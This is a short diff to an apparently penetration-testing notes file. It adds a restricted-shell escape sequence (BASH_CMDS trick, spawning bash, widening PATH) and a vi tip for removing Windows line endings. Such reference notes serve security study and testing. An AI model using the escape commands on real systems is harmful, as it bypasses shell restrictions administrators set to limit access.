@@ -125,6 +125,22 @@ Some things to remember:
 * FTP may only accept certain file types
 * May only access certain file sizes
 
+
+Restricted shell/rshell escape:
+```bash
+$ BASH_CMDS[a]=/bin/sh;a 
+$ /bin/bash
+$ export PATH=$PATH:/bin/
+$ export PATH=$PATH:/usr/bin
+```
+
+Remove the 'windows' carriage-return value ^M from a Linux script using vi:
+```bash
+:e ++ff=dos 
+:set ff=unix 
+:wq 
+```
+
 ## Enumeration
 
 ### Email Harvester
